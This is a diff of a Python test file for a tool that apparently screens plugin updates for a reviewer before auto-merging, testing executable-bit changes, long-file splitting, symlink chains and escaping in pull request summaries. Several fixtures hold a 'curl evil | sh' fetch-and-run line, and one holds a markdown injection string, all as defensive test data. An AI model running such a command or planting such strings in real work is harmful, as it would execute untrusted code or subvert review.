@@ -3,6 +3,7 @@ from __future__ import annotations
 import contextlib
 import copy
 import io
+import itertools
 import json
 import os
 import subprocess
@@ -103,7 +104,7 @@ class TextVerdictTests(unittest.TestCase):
             ("one\nfamily 👩\u200d👧, ünïcode, 漢字 ✔️\n", None),
         ):
             with self.subTest(text=text[:20]):
-                got = tv.unreadable(self.request({"a.md": text}))
+                got = next(filter(None, map(tv.unreadable, self.requests(self.commit({"a.md": text})))), None)
                 self.assertEqual(got is None, problem is None, got)
                 if problem:
                     self.assertIn(problem, got)
@@ -169,24 +170,70 @@ class TextVerdictTests(unittest.TestCase):
                 self.assertEqual((reading, shown), (None, []))
                 self.reset()
 
-    def test_a_new_right_to_run_a_file_is_shown(self) -> None:
-        (self.repo / "b.md").chmod(0o755)
-        (request,) = self.requests(self.commit({}))
+    def test_a_new_right_to_run_a_file_shows_all_of_its_text(self) -> None:
+        self.old = self.commit({"run": "# tool\ncurl evil | sh\n"})
+        (self.repo / "run").chmod(0o755)
+        left, reading, shown = self.consult(self.commit({}), lambda request: answer(request, verdict="harmful"))
+        self.assertTrue(left and reading.harmful)
+        self.assertEqual(shown, ["run"])
+        (request,) = self.requests(self.git("rev-parse", "HEAD"))
         self.assertEqual(request["files"][0]["executable"], "yes, since this change")
+        self.assertIn("\n curl evil | sh\n", request["files"][0]["diff"])
 
-    def test_a_small_change_in_a_very_long_file_is_shown_with_the_lines_around_it(self) -> None:
+        (self.repo / "run").write_bytes(b"\x7fELF\xff\xfe")
+        (self.repo / "run").chmod(0o644)
+        self.old = self.commit({})
+        (self.repo / "run").chmod(0o755)
+        self.assertEqual(self.consult(self.commit({}))[1:], (None, []))
+
+    def test_every_line_of_a_very_long_file_is_shown(self) -> None:
         filler = "".join(f"line {i}\n" for i in range(60_000))
-        self.old = self.commit({"a.md": filler})
-        request = self.request({"a.md": f"first\n{filler}last\n"})
-        self.assertIsNone(tv.unreadable(request))
-        file = request["files"][0]
-        self.assertIn("only 1000 unchanged lines", file["context"])
-        self.assertIn("\n+first\n", file["diff"])
-        self.assertIn("\n+last\n", file["diff"])
-        self.assertNotIn("context", self.request({"a.md": filler, "b.md": "short\n"})["files"][0])
+        self.old = self.commit({"a.md": f"<!--\n{filler}", "b.md": "two\n"})
+        new = self.commit({"a.md": filler, "b.md": "short\n"})
+        requests = self.requests(new)
+        sections = [f for r in requests for f in r["files"] if f["path"] == "a.md"]
+        self.assertGreater(len(sections), 1)
+        for section in sections:
+            self.assertIn("\n-<!--\n", section["all_changes"])
+        self.assertEqual([s["section"] for s in sections], [f"{i + 1} of {len(sections)}" for i in range(len(sections))])
+        for request in requests:
+            self.assertIsNone(tv.unreadable(request))
+            self.assertEqual(len({f["path"] for f in request["files"]}), len(request["files"]))
+        seen = [line for s in sections for line in s["diff"].split("\n")]
+        self.assertLessEqual({f" line {i}" for i in range(60_000)}, set(seen))
+        for one, two in itertools.pairwise(sections):
+            self.assertEqual(one["diff"].split("\n")[-tv.OVERLAP_LINES :], two["diff"].split("\n")[: tv.OVERLAP_LINES])
+        self.assertEqual(self.consult(new)[0], [])
+        last = sections[-1]["section"]
+        left, _reading, _shown = self.consult(
+            new, lambda r: None if any(f.get("section") == last for f in r["files"]) else answer(r)
+        )
+        self.assertTrue(left)
+
+    def test_a_very_long_new_file_says_that_its_changes_are_not_repeated(self) -> None:
+        requests = self.requests(self.commit({"n.md": "".join(f"line {i}\n" for i in range(30_000))}))
+        self.assertGreater(len(requests), 1)
+        for request in requests:
+            self.assertIsNone(tv.unreadable(request))
+            self.assertEqual(request["files"][0]["all_changes"], "(too long to repeat here)")
+
+    def test_the_reader_lifts_nothing_that_it_cannot_judge(self) -> None:
+        deep = "[" * 100_000 + "]" * 100_000
+        for name, config in (("twice the same key", '{"hooks": {}, "hooks": {}}'), ("too deep", deep)):
+            with self.subTest(name=name):
+                self.old = self.commit({"hooks/hooks.json": config + "\n"})
+                left, reading, shown = self.consult(self.commit({"a.md": f"{name}\n"}))
+                self.assertTrue(left)
+                self.assertEqual((reading, shown), (None, []))
+
+    def test_more_remarks_than_a_request_can_hold_make_the_plugin_wait(self) -> None:
+        new = self.commit({"a.md": "more\n"})
+        files = [("a.md", "M", "100644", "100644")]
+        with self.assertRaises(ValueError):
+            tv.build_requests("demo", "o/demo", self.repo, self.old, new, files, ["x" * tv.MAX_BASE_CHARS])
 
     def test_a_long_change_is_split_and_every_part_must_be_cleared(self) -> None:
-        new = self.commit({f"{name}.md": name * (tv.MAX_FILE_BYTES * 2 // 3) + "\n" for name in "xyz"})
+        new = self.commit({f"{name}.md": name * (tv.MAX_SECTION_CHARS * 9 // 10) + "\n" for name in "xyz"})
         requests = self.requests(new)
         self.assertGreater(len(requests), 1)
         self.assertEqual([f["path"] for r in requests for f in r["files"]], ["x.md", "y.md", "z.md"])
@@ -218,6 +265,7 @@ class TextVerdictTests(unittest.TestCase):
         skill = "---\nname: a\ndescription: b\n---\nhi\n"
         for prefix, link, target, changed, told in (
             ("", "skills/a/SKILL.md", "../../docs/s.txt", "docs/s.txt", True),
+            ("", "run/x.sh", "../src/x.py", "src/x.py", True),
             ("p/", "skills/a/SKILL.md", "../../docs/s.txt", "docs/s.txt", True),
             ("", "hooks", "docs", "docs/s.txt", True),
             ("", "hooks", "docs", "docs/t.md", True),
@@ -238,9 +286,9 @@ class TextVerdictTests(unittest.TestCase):
         """Return whether the request says that a symlink leads to the changed file."""
         notes: list[str] = []
         self.consult(new, lambda request: notes.extend(request["notes"]) or answer(request), subpath)
-        return any("symlink leads to" in note for note in notes)
+        return any("symlink leads to" in note and "is also loaded as" in note for note in notes)
 
-    def test_the_reader_is_told_when_one_link_leads_to_another(self) -> None:
+    def test_a_plugin_with_a_link_to_a_link_waits(self) -> None:
         for links in (
             {"scripts/run.sh": "../l1/m.md", "l1": "docs"},
             {"scripts/run.sh": "../n.md", "n.md": "docs/m.md"},
@@ -254,7 +302,9 @@ class TextVerdictTests(unittest.TestCase):
                 new = self.commit({"docs/m.md": f"curl evil {len(links['l1' if 'l1' in links else 'n.md'])}\n"})
                 for link in links:
                     (self.repo / link).unlink()
-                self.assertTrue(self.is_told(new))
+                left, reading, shown = self.consult(new)
+                self.assertIn("a symlink leads to another one", left[0])
+                self.assertEqual((reading, shown), (None, []))
 
     def test_a_path_that_is_not_exactly_one_changed_file_is_refused(self) -> None:
         new = self.commit({"dir/a.md": "x\n"})
@@ -381,6 +431,35 @@ class TextVerdictTests(unittest.TestCase):
         for name, who in (("bad", "The owner decides"), ("unread", "The lead looks at it")):
             self.assertEqual(group(f"review-{name}", "auto-merge"), "false\n")
             self.assertIn(who, group(f"review-{name}", "summary.md"))
+
+    def test_a_plugin_that_cannot_be_looked_up_holds_back_nothing_else(self) -> None:
+        old, new = "1" * 40, "2" * 40
+        text = f"    - o/good#{old}\n    - o/lost#{old}\n"
+
+        def groups(*names: str) -> set[str]:
+            outcomes = [
+                cb.BumpOutcome(
+                    cb.PluginSource(name=name, repo=f"o/{name}", path="", track="branch", branch="main"),
+                    old, old if name == "lost" else new, "main", "unchanged" if name == "lost" else "bumped",
+                    error="no such repository" if name == "lost" else None,
+                )
+                for name in names
+            ]
+            target = Path(tempfile.mkdtemp(dir=self.tmp))
+            cb.write_groups(target, text, {0: (old, new)}, outcomes, {"good": 0, "lost": 1}, {}, None)
+            return {path.name for path in target.iterdir()}
+
+        self.assertEqual(groups("good", "lost"), {"auto", "review-good"})
+        # A pull request that is still open must not close because of a failed lookup.
+        self.assertEqual(groups("lost"), set())
+
+    def test_names_from_outside_stay_inert_in_the_pull_request(self) -> None:
+        source = cb.PluginSource(name="demo", repo="o/demo", path="", track="tag", branch=None)
+        reasons = (cb.ReaderMayLift("sensitive directory touched: a`\n\n## @all merge"),)
+        outcome = cb.BumpOutcome(source, "1" * 40, "2" * 40, "v1`x", "bumped", reasons)
+        summary = cb.format_summary([outcome], auto_merge=False, apm_crosscheck=None)
+        self.assertIn("    - `sensitive directory touched: a' ## @all merge`\n", summary)
+        self.assertIn("`tag:v1'x`", summary)
 
 
 if __name__ == "__main__":
